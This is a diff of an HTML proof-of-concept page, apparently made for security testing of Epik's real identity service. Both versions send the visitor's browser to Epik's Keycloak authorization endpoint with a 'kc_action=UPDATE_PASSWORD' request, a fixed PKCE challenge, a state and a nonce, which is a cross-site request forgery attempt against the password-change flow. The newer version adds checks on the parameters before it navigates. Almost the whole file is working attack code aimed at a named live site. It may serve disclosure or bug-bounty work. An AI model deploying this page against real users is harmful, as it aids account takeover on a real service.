@@ -2,30 +2,53 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Epik CSRF PoC</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Epik CSRF Test</title>
 </head>
 <body>
-    <h2>Epik UPDATE_PASSWORD CSRF Test</h2>
-    <button onclick="run()">Run PoC</button>
+<h2>Epik UPDATE_PASSWORD Request Test</h2>
+<button id="run">Run PoC</button>
+<pre id="status">Ready</pre>
 <script>
-    function run() {
-        const url =
-            "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth" +
-            "?client_id=account-console" +
-            "&redirect_uri=https%3A%2F%2Fid.epik.com%2Fauth%2Frealms%2Fepik%2Faccount%2Faccount-security%2Fsigning-in" +
-            "&response_mode=query" +
-            "&response_type=code" +
-            "&scope=openid" +
-            "&kc_action=UPDATE_PASSWORD" +
-            "&code_challenge=9ji9fT-qS1DjIELPV1JbLcRsEo_02gC_sepajf8o6Og" +
-            "&code_challenge_method=S256";
-        const form = document.createElement("form");
-        form.method = "GET";
-        form.action = url;
-        form.target = "_self";
-        document.body.appendChild(form);
-        form.submit();
+"use strict";
+const TARGET =
+"https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth";
+const PARAMETERS = [
+    ["client_id", "account-console"],
+    ["redirect_uri",
+     "https://id.epik.com/auth/realms/epik/account/account-security/signing-in"],
+    ["state", "6aab2612-14e6-42c1-bc5f-124befe8cb32"],
+    ["response_mode", "query"],
+    ["response_type", "code"],
+    ["scope", "openid"],
+    ["nonce", "82b40efe-cce0-469b-bf0a-ddeae88d26b1"],
+    ["kc_action", "UPDATE_PASSWORD"],
+    ["code_challenge",
+     "9ji9fT-qS1DjIELPV1JbLcRsEo_02gC_sepajf8o6Og"],
+    ["code_challenge_method", "S256"]
+];
+document.getElementById("run").addEventListener("click", function () {
+    const params = new URLSearchParams();
+    for (const [key, value] of PARAMETERS) {
+        params.append(key, value);
     }
+    const requestURL = TARGET + "?" + params.toString();
+    // Validate all 10 parameters
+    const generated = new URL(requestURL);
+    const missing = PARAMETERS.filter(([key, value]) =>
+        generated.searchParams.get(key) !== value
+    );
+    if (missing.length > 0 || generated.searchParams.size !== 10) {
+        document.getElementById("status").textContent =
+            "Validation failed: " + JSON.stringify(missing);
+        return;
+    }
+    document.getElementById("status").textContent =
+        "All 10 parameters validated.\n\n" + requestURL;
+    console.log("Full GET Request:", requestURL);
+    // Navigate using a GET request
+    window.location.assign(requestURL);
+});
 </script>
 </body>
 </html>
